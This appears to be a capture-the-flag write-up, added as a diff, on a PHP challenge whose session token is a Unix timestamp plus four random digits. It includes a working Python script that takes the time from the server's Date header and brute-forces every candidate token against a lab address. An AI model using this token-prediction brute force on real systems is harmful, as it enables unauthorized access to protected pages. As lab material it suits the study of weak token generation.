@@ -1,0 +1,42 @@
+
+
+When accessing the web for the first time with /?token=1, the server responds with a session cookie "PHPSESSID" and a message "Malicious Activity Detected". but in the code line "$_SESSION['token'] = time() . rand(1000,9999);", this means that the token consists of a timestamp(seconds) + 4 random digits (1000-9999), so we can assume that the token is stored in the session.
+INFORMATION THAT CAN BE USED
+
+-PHPSESSID: allows us to maintain sessions between requests -token: formed with time()*4 random numbers (1000-9999) -time: from the Date header:
+EXPLOITATION
+
+Purpose Guessing valid tokens by predicting the combination of time() + rand() created when the session was first created. Steps -Trigger session and save PHPSESSID -Take time from Date header -Create timestamp+rand(1000-9999) combination -Send all possible combinations in the same session until you get different response from “Malicious Activity Detected”.
+SCRIPT
+
+import requests import time
+Target URL
+
+url = 'http://10.0.160.47/'
+Create an HTTP session (to keep PHPSESSID the same)
+
+session = requests.Session()
+STEP 1: Initial request to create a session
+
+r1 = session.get(url + '?token=1') # trigger pembuatan session server_date = r1.headers.get('Date')
+STEP 2: Get timestamp from Date header
+
+from email.utils import parsedate_to_datetime ts = int(parsedate_to_datetime(server_date).timestamp()) print(f"[+] Got timestamp from server: {ts}") print(f"[+] Using PHPSESSID: {session.cookies.get('PHPSESSID')}")
+STEP 3: Bruteforce combination token (timestamp +
+
+rand(1000,9999)) print("[*] Bruteforcing token...")
+
+for rand in range(1000, 10000):
+
+token = f"{ts}{rand}"
+r2 = session.get(url, params={'token': token})
+if "Malicious Activity" not in r2.text:
+    print(f" VALID TOKEN FOUND: {token}")
+    print(r2.text)
+    break
+
+else:
+
+print("[-] Token not found. Try adding +/- 1 second 
+
+timestamp if necessary.")
